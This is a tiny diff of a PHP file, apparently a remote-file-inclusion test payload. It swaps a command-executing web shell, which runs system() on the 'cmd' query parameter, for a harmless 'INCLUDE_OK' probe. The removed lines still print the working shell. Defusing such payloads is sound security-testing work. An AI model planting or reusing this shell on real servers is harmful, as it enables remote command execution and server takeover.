@@ -1,7 +1,4 @@
 <?php
-if (isset($_GET['cmd'])) {
-    system($_GET['cmd']);   // Execute system commands
-} else {
-    echo "NO_CMD";
-}
+// probe.php — safe, non-executable proof of inclusion
+echo "INCLUDE_OK: probe served from attacker host";
 ?>
